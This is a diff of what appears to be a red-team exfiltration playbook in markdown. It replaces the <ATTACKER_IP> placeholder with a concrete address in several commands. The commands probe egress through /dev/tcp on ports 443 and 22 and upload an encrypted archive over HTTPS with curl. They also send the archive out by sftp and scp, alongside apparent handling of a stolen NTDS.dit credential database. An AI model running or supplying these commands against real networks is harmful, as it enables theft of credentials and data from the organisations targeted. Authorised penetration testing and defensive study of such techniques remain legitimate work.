@@ -48,8 +48,8 @@ Get-PSDrive C | Select-Object Used,Free
 ### Egress & Protocol Availability
 ```bash
 # Test secure egress ports
-timeout 2 bash -c 'echo > /dev/tcp/<ATTACKER_IP>/443' && echo "HTTPS OPEN"
-timeout 2 bash -c 'echo > /dev/tcp/<ATTACKER_IP>/22' && echo "SSH/SFTP OPEN"
+timeout 2 bash -c 'echo > /dev/tcp/172.16.5.200/443' && echo "HTTPS OPEN"
+timeout 2 bash -c 'echo > /dev/tcp/172.16.5.200/22' && echo "SSH/SFTP OPEN"
 ```
 
 > [!CHECK]  
@@ -228,17 +228,17 @@ cat chunk_* > large_ntds_restored.dit
 python3 -m uploadserver 443 --server-certificate server.pem
 
 # Target: Upload via cURL
-curl -k -X POST https://<ATTACKER_IP>/upload -F 'files=@encrypted_archive.tar.gz.enc'
+curl -k -X POST https://172.16.5.200/upload -F 'files=@encrypted_archive.tar.gz.enc'
 ```
 
 ### SFTP / SCP (Encrypted Transit)
 ```bash
 # Batch SFTP upload
 echo "put encrypted_archive.tar.gz.enc" > sftp_batch.txt
-sftp -b sftp_batch.txt user@<ATTACKER_IP>
+sftp -b sftp_batch.txt user@172.16.5.200
 
 # SCP with compression
-scp -C encrypted_archive.tar.gz.enc user@<ATTACKER_IP>:/tmp/
+scp -C encrypted_archive.tar.gz.enc user@172.16.5.200:/tmp/
 ```
 
 ---
